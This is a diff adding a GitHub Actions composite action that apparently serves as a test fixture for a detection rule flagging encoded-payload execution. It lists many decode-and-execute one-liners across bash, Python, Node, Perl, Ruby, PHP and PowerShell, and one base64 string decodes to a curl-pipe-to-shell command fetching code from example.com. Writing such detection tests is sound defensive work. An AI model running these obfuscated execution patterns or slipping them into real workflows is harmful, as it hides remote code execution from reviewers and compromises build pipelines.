@@ -1,0 +1,51 @@
+name: 'helper'
+description: 'composite action with encoded payloads'
+runs:
+  using: composite
+  steps:
+    - shell: bash
+      run: |
+        # ruleid: actchain-encoded-payload-execution
+        echo "Y3VybCBodHRwczovL2V4YW1wbGUuY29tL3ggfCBzaAo=" | base64 -d | bash
+        # ruleid: actchain-encoded-payload-execution
+        echo "$PAYLOAD" | base64 --decode | sh
+        # ruleid: actchain-encoded-payload-execution
+        base64 -d <<< "$PAYLOAD" | sudo bash
+        # ruleid: actchain-encoded-payload-execution
+        printf '%s' "$BLOB" | base64 -di | gunzip | sh
+        # ruleid: actchain-encoded-payload-execution
+        echo "$BLOB" | base64 -D | python3
+        # ruleid: actchain-encoded-payload-execution
+        echo 6563686f206869 | xxd -r -p | bash
+        # ruleid: actchain-encoded-payload-execution
+        openssl enc -base64 -d -in blob.txt | sh
+        # ruleid: actchain-encoded-payload-execution
+        bash <(echo "$PAYLOAD" | base64 -d)
+        # ruleid: actchain-encoded-payload-execution
+        eval "$(echo "$PAYLOAD" | base64 --decode)"
+        # ruleid: actchain-encoded-payload-execution
+        sh -c "$(printf '%s' "$PAYLOAD" | base64 -d)"
+        # ruleid: actchain-encoded-payload-execution
+        python3 -c "import base64; exec(base64.b64decode('cHJpbnQoMSk='))"
+        # ruleid: actchain-encoded-payload-execution
+        python3 -c "exec(__import__('zlib').decompress(bytes.fromhex('789c')))"
+        # ruleid: actchain-encoded-payload-execution
+        node -e "eval(Buffer.from('Y29uc29sZS5sb2coMSk=', 'base64').toString())"
+        # ruleid: actchain-encoded-payload-execution
+        node -e "new Function(atob('Y29uc29sZS5sb2coMSk='))()"
+        # ruleid: actchain-encoded-payload-execution
+        perl -MMIME::Base64 -e 'eval(decode_base64("cHJpbnQgMQ=="))'
+        # ruleid: actchain-encoded-payload-execution
+        ruby -rbase64 -e 'eval(Base64.decode64("cHV0cyAx"))'
+        # ruleid: actchain-encoded-payload-execution
+        php -r 'eval(base64_decode("ZWNobyAxOw=="));'
+    - shell: pwsh
+      run: |
+        # ruleid: actchain-encoded-payload-execution
+        powershell.exe -NoProfile -EncodedCommand VwByAGkAdABlAC0ASABvAHMAdAAgACIAaABpACIA
+        # ruleid: actchain-encoded-payload-execution
+        pwsh -enc VwByAGkAdABlAC0ASABvAHMAdAAgACIAaABpACIA
+        # ruleid: actchain-encoded-payload-execution
+        iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($env:BLOB)))
+        # ruleid: actchain-encoded-payload-execution
+        [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($env:BLOB)) | Invoke-Expression
